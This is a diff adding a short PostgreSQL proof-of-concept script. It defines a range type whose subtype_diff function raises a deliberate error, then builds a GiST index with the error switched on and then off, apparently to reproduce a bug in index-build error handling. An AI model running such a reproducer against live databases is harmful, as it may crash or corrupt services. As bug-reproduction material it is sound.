@@ -1,0 +1,22 @@
+SELECT set_config('my_poc.fail_subdiff', 'off', false);
+
+create or replace function inet_subdiff(inet,inet) returns float8 language plpgsql immutable as $f$
+begin
+    if current_setting('my_poc.fail_subdiff', true) = 'on' then
+        raise exception 'PoC: Simulated error to trigger vulnerability';
+    end if;
+    return ($2 - $1)::float8;
+end;
+$f$;
+
+create type inetrange as range (subtype = inet, subtype_diff = inet_subdiff);
+
+create table inetr as
+select inetrange(inet '0.0.0.0' + i, inet '0.0.0.0' + i + 1) as r
+from generate_series(0,65534) i;
+
+SELECT set_config('my_poc.fail_subdiff', 'on', false);
+create index inetr_idx on inetr using gist (r);
+
+SELECT set_config('my_poc.fail_subdiff', 'off', false);
+create index inetr_idx on inetr using gist (r);
